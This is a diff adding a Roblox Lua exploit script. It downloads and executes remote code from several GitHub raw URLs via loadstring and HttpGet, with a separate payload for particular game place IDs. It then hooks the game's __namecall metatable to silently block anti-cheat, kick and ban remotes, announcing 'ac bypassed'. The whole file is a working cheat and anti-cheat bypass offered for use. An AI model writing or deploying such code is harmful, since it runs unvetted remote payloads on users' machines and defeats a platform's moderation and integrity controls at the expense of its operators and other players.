@@ -1,0 +1,60 @@
+game:GetService('Players').LocalPlayer.CharacterAdded:Wait()
+loadstring(game:HttpGet('https://raw.githubusercontent.com/alebinh60/asmobile/refs/heads/main/anhyeuvy'))()
+
+loadstring(game:HttpGet('https://raw.githubusercontent.com/yuvic123/SKIDO-V3/refs/heads/main/fixed%20fireclick'))()
+
+local placeId = game.PlaceId
+
+if placeId == 17887390746 or placeId == 17887392216 or placeId == 17793786340 or placeId == 14202073004 then
+    loadstring(game:HttpGet('https://raw.githubusercontent.com/alebinh60/asmobile/refs/heads/main/unnamed'))()
+
+    return
+end
+
+local isDaHood = (game.PlaceId == 2788229376)
+
+if not game:IsLoaded() then
+    game.Loaded:Wait()
+end
+if getnamecallmethod then
+    loadstring(game:HttpGet('https://raw.githubusercontent.com/Pixeluted/adoniscries/main/Source.lua', true))()
+end
+
+coroutine.wrap(function()
+    local success, err = pcall(function()
+        local gamerawmetatable = getrawmetatable(game)
+
+        setreadonly(gamerawmetatable, false)
+
+        old__namecall1 = gamerawmetatable.__namecall
+        gamerawmetatable.__namecall = newcclosure(function(self, ...)
+            local args = {...}
+            local remoteName = tostring(args[1])
+            local blockedRemotes = {
+                TeleportDetect = true,
+                CHECKER_1 = true,
+                CHECKER = true,
+                GUI_CHECK = true,
+                OneMoreTime = true,
+                checkingSPEED = true,
+                BANREMOTE = true,
+                PERMAIDBAN = true,
+                KICKREMOTE = true,
+                BR_KICKPC = true,
+                BR_KICKMOBILE = true,
+            }
+
+            if blockedRemotes[remoteName] then
+                return
+            end
+
+            return old__namecall1(self, ...)
+        end)
+    end)
+
+    if not success then
+        warn('[Anti-RemoteBlock] Executor not support hook metatable (__namecall). Skipped.')
+    end
+
+    warn('[+] grave.best -> ac bypassed')
+end)()
